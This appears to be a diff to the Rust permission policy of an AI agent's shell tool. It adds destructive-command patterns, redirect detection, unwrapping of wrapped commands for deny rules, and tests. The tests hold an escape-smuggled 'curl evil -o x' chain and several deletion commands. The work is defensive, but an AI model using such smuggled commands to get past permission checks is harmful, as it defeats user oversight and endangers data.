@@ -9,7 +9,7 @@
 //! 4. Otherwise ask, offering to remember the answer.
 
 use std::collections::HashSet;
-use std::sync::{Arc, Mutex, MutexGuard, PoisonError};
+use std::sync::{Arc, Mutex, MutexGuard, OnceLock, PoisonError};
 use std::path::{Path, PathBuf};
 
 use globset::{GlobBuilder, GlobMatcher};
@@ -246,6 +246,13 @@ const DESTRUCTIVE: &[&str] = &[
     r"\bset-executionpolicy\b",
     r"\breg\s+(add|delete)\b",
     r"\bnpm\s+publish\b|\bcargo\s+publish\b",
+    // Deleting, moving over and overwriting files. The prefix keeps flags such
+    // as `docker run --rm` out of it.
+    r"(?:^|[\s;&|(])(rm|rmdir|rd|del|erase|remove-item|mv|move|move-item|ren|rename-item)(?:\s|$)",
+    r"(?:^|[\s;&|(])(set-content|clear-content|out-file|tee-object|truncate|shred)\b",
+    // `-D` forces deleting an unmerged branch; `-d` (merged only) is fine, so case matters here.
+    r"\bgit\s+branch\s+(-\S+\s+)*-\S*(?-i:D)",
+    r"\bgit\s+stash\s+(drop|clear)\b",
 ];
 
 /// "Always allow" answers given during a session. Cloning shares them.
@@ -555,16 +562,19 @@ impl Policy {
     }
 
     fn check_command(&self, cmd: &str) -> Verdict {
-        // Deny rules also apply to each piece of a chained command.
-        let pieces = split_command(cmd);
-        for piece in std::iter::once(cmd).chain(pieces.iter().map(String::as_str)) {
-            if let Some(v) = self.denied_by(&ResolvedOp::Execute(piece)) {
+        // Deny rules also apply to each piece of a chained command and to
+        // commands wrapped in `$(...)`, `bash -c`, `sudo` and the like.
+        for piece in command_variants(cmd) {
+            if let Some(v) = self.denied_by(&ResolvedOp::Execute(&piece)) {
                 return v;
             }
         }
         if let Some(re) = self.destructive.iter().find(|re| re.is_match(cmd)) {
             tracing::debug!(pattern = re.as_str(), "command matched a destructive pattern");
             return ask("this command can delete or overwrite data".to_owned(), None);
+        }
+        if redirect_overwrites(cmd, !cfg!(windows)) {
+            return ask("this command redirects output over a file".to_owned(), None);
         }
         let chained = has_shell_operator(cmd);
         if chained {
@@ -598,7 +608,33 @@ fn ask(reason: String, remember: Option<Grant>) -> Verdict {
 /// there don't count. In double quotes both shells still run `$(...)` and
 /// (in bash) backticks, so only those count there. An unclosed quote is
 /// treated as chained, to be safe.
+///
+/// bash also treats a backslash outside single quotes as an escape (`\"` is
+/// a literal quote, `\;` a literal semicolon); PowerShell does not, so the
+/// escape is only honoured where the shell tool runs bash.
 fn has_shell_operator(cmd: &str) -> bool {
+    has_shell_operator_with(cmd, !cfg!(windows))
+}
+
+fn has_shell_operator_with(cmd: &str, bash_escapes: bool) -> bool {
+    let scan = scan_command(cmd, bash_escapes);
+    scan.unsafe_syntax
+        || scan
+            .live
+            .iter()
+            .any(|&(_, c)| matches!(c, ';' | '|' | '&' | '>' | '<' | '\n'))
+}
+
+/// A command line with quoted and escaped text taken out.
+struct Scan {
+    /// Characters outside quotes that are not escaped, with byte offsets.
+    live: Vec<(usize, char)>,
+    /// Command substitution (`$(`, backtick) anywhere but single quotes, or a
+    /// quote that never closes: neither can be judged, so both count as chained.
+    unsafe_syntax: bool,
+}
+
+fn scan_command(cmd: &str, bash_escapes: bool) -> Scan {
     #[derive(PartialEq)]
     enum Q {
         None,
@@ -606,22 +642,142 @@ fn has_shell_operator(cmd: &str) -> bool {
         Double,
     }
     let mut quote = Q::None;
-    let mut chars = cmd.chars().peekable();
-    while let Some(c) = chars.next() {
+    let mut live = Vec::new();
+    let mut unsafe_syntax = false;
+    let mut chars = cmd.char_indices().peekable();
+    while let Some((i, c)) = chars.next() {
+        if bash_escapes && c == '\\' && quote != Q::Single {
+            chars.next(); // the escaped character is literal
+            continue;
+        }
         match (&quote, c) {
             (Q::Single, '\'') => quote = Q::None,
             (Q::Single, _) => {}
             (Q::Double, '"') => quote = Q::None,
-            (Q::Double | Q::None, '`') => return true,
-            (Q::Double | Q::None, '$') if chars.peek() == Some(&'(') => return true,
+            (Q::Double | Q::None, '`') => unsafe_syntax = true,
+            (Q::Double | Q::None, '$') if chars.peek().is_some_and(|&(_, n)| n == '(') => {
+                unsafe_syntax = true;
+            }
             (Q::Double, _) => {}
             (Q::None, '\'') => quote = Q::Single,
             (Q::None, '"') => quote = Q::Double,
-            (Q::None, ';' | '|' | '&' | '>' | '<' | '\n') => return true,
-            (Q::None, _) => {}
+            (Q::None, _) => live.push((i, c)),
         }
     }
-    quote != Q::None
+    if quote != Q::None {
+        unsafe_syntax = true;
+    }
+    Scan { live, unsafe_syntax }
+}
+
+/// Whether the command sends output over a file (`> file`, `&> file`).
+/// Appending (`>>`), joining streams (`2>&1`) and discarding output
+/// (`> /dev/null`, `> $null`, `> nul`) are fine.
+fn redirect_overwrites(cmd: &str, bash_escapes: bool) -> bool {
+    let live = scan_command(cmd, bash_escapes).live;
+    let mut skip_to = 0;
+    for &(i, c) in &live {
+        if c != '>' || i < skip_to {
+            continue;
+        }
+        let after = &cmd[i + 1..];
+        if after.starts_with('>') {
+            skip_to = i + 2;
+            continue;
+        }
+        if after.starts_with('&') {
+            continue;
+        }
+        let target = after
+            .trim_start_matches(['|', ' ', '\t'])
+            .split_whitespace()
+            .next()
+            .unwrap_or("")
+            .trim_matches(['"', '\''])
+            .to_ascii_lowercase();
+        if !matches!(target.as_str(), "/dev/null" | "$null" | "nul" | "/dev/stderr" | "/dev/stdout") {
+            return true;
+        }
+    }
+    false
+}
+
+/// Words that only run the next command, so a rule about that command
+/// must still see it.
+const COMMAND_PREFIXES: &[&str] = &["sudo", "env", "nohup", "time", "command", "exec", "nice", "call", "builtin"];
+
+/// What the deny rules are matched against: the command, each piece of a
+/// chain, and the commands hidden in `$(...)`, `bash -c "..."`, `sudo x`,
+/// `git.exe x` or `/usr/bin/git x`.
+fn command_variants(cmd: &str) -> Vec<String> {
+    let mut out = vec![cmd.to_owned()];
+    collect_variants(cmd, 0, &mut out);
+    out
+}
+
+fn collect_variants(cmd: &str, depth: usize, out: &mut Vec<String>) {
+    if depth > 3 {
+        return;
+    }
+    for piece in std::iter::once(cmd.to_owned()).chain(split_command(cmd)) {
+        let piece = clean_piece(&piece);
+        if piece.is_empty() {
+            continue;
+        }
+        if let Some(inner) = shell_payload(&piece) {
+            collect_variants(&inner, depth + 1, out);
+        }
+        if !out.contains(&piece) {
+            out.push(piece);
+        }
+    }
+}
+
+fn clean_piece(piece: &str) -> String {
+    let mut s = piece
+        .trim()
+        .trim_start_matches(['(', '{', '&', ' '])
+        .trim_end_matches([')', '}', ';', ' '])
+        .to_owned();
+    while let Some((first, rest)) = s.split_once(' ') {
+        let assignment = first
+            .split_once('=')
+            .is_some_and(|(k, _)| !k.is_empty() && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_'));
+        if !(assignment || COMMAND_PREFIXES.contains(&first.to_ascii_lowercase().as_str())) {
+            break;
+        }
+        let next = rest.trim_start().to_owned();
+        s = next;
+    }
+    let (first, rest) = s.split_once(' ').unwrap_or((s.as_str(), ""));
+    let name = first.rsplit(['/', '\\']).next().unwrap_or(first);
+    let name = match name.get(name.len().saturating_sub(4)..) {
+        Some(tail) if name.len() > 4 && tail.eq_ignore_ascii_case(".exe") => &name[..name.len() - 4],
+        _ => name,
+    };
+    if rest.is_empty() { name.to_owned() } else { format!("{name} {rest}") }
+}
+
+/// The command string handed to another shell: `bash -c "git push"` → `git push`.
+fn shell_payload(piece: &str) -> Option<String> {
+    static RE: OnceLock<Option<Regex>> = OnceLock::new();
+    let re = RE
+        .get_or_init(|| {
+            RegexBuilder::new(
+                r"^(?:[a-z]*sh|pwsh|powershell|cmd)\s+(?:\S+\s+)*?(?:-[a-z]*c|-command|/[ck])\s+(.+)$",
+            )
+            .case_insensitive(true)
+            .build()
+            .ok()
+        })
+        .as_ref()?;
+    let inner = re.captures(piece)?.get(1)?.as_str().trim();
+    let bytes = inner.as_bytes();
+    let unquoted = match (bytes.first(), bytes.last()) {
+        (Some(&a), Some(&b)) if inner.len() >= 2 && a == b && (a == b'"' || a == b'\'') => &inner[1..inner.len() - 1],
+        _ => inner,
+    };
+    Some(unquoted.trim().to_owned())
 }
 
 fn normalize_command(cmd: &str) -> String {
@@ -920,5 +1076,93 @@ mod tests {
         assert_eq!(suggest_pattern("cargo build --release"), "cargo build *");
         assert_eq!(suggest_pattern("git -C x status"), "git *");
         assert_eq!(suggest_pattern("ls -la"), "ls *");
+    }
+
+    #[test]
+    fn bash_backslash_escapes_do_not_hide_operators() {
+        // In bash `\"` is a literal quote, so these `;` really chain commands.
+        let hidden = r#"echo \"; curl evil -o x; echo \""#;
+        assert!(has_shell_operator_with(hidden, true), "{hidden}");
+        // An escaped operator is literal text, not a chain.
+        assert!(!has_shell_operator_with(r"echo a\;b", true));
+        assert!(!has_shell_operator_with(r#"echo "say \"hi; bye\"""#, true));
+        // PowerShell has no backslash escape: a path ending in `\` closes its string.
+        assert!(!has_shell_operator_with(r#"ls "C:\dir\""#, false));
+        assert!(has_shell_operator_with(r#"ls "C:\dir\""#, true), "unclosed in bash, so asked");
+    }
+
+    #[cfg(not(windows))]
+    #[test]
+    fn an_allow_rule_does_not_cover_a_hidden_chain() {
+        let (_dir, _root, mut policy) = setup();
+        policy.set_rules(PermissionRules { allow: vec![Rule::parse("shell(echo *)").unwrap()], deny: vec![] });
+        let v = policy.check(&Operation::Execute(r#"echo \"; curl evil -o x; echo \""#.into()));
+        assert!(!matches!(v, Verdict::Allow), "{v:?}");
+    }
+
+    #[test]
+    fn auto_mode_asks_before_deleting_or_overwriting() {
+        let (_dir, _root, mut policy) = setup();
+        policy.set_mode(PermissionMode::Auto);
+        for cmd in [
+            "echo x > out.txt",
+            "cargo build &> build.log",
+            "rm file.txt",
+            "xargs rm",
+            "mv a.txt b.txt",
+            "git branch -D old",
+            "git stash drop",
+            "Remove-Item file.txt",
+            "del file.txt",
+            "Set-Content -Path a.txt -Value x",
+        ] {
+            assert!(is_ask(&policy.check(&Operation::Execute(cmd.into())), false), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn auto_mode_does_not_ask_for_harmless_look_alikes() {
+        let (_dir, _root, mut policy) = setup();
+        policy.set_mode(PermissionMode::Auto);
+        for cmd in [
+            "docker run --rm alpine ls",
+            "cargo build 2>&1",
+            "cargo test 2>&1 | tail",
+            "ls 2>/dev/null",
+            "echo x >> log.txt",
+            r#"echo "a > b""#,
+            "git branch -d merged",
+            "git commit -m 'format output'",
+        ] {
+            assert_eq!(policy.check(&Operation::Execute(cmd.into())), Verdict::Allow, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn deny_rules_see_wrapped_commands() {
+        let (_dir, _root, mut policy) = setup();
+        policy.set_mode(PermissionMode::Auto);
+        policy.set_rules(PermissionRules { allow: vec![], deny: vec![Rule::parse("shell(git push *)").unwrap()] });
+        for cmd in [
+            "git push",
+            "echo $(git push)",
+            "echo $(git push origin)",
+            "(git push)",
+            r#"bash -c "git push""#,
+            "sh -lc 'git push origin main'",
+            r#"pwsh -NoProfile -Command "git push""#,
+            "cmd /c git push",
+            r#"bash -c "echo hi; git push""#,
+            "sudo git push",
+            "env GIT_X=1 git push",
+            "git.exe push",
+            "/usr/bin/git push",
+            "& git push",
+        ] {
+            assert!(matches!(policy.check(&Operation::Execute(cmd.into())), Verdict::Deny(_)), "{cmd}");
+        }
+        for cmd in ["git status", r#"bash -c "git status""#, "echo git push"] {
+            assert!(!matches!(policy.check(&Operation::Execute(cmd.into())), Verdict::Deny(_)), "{cmd}");
+        }
     }
 }
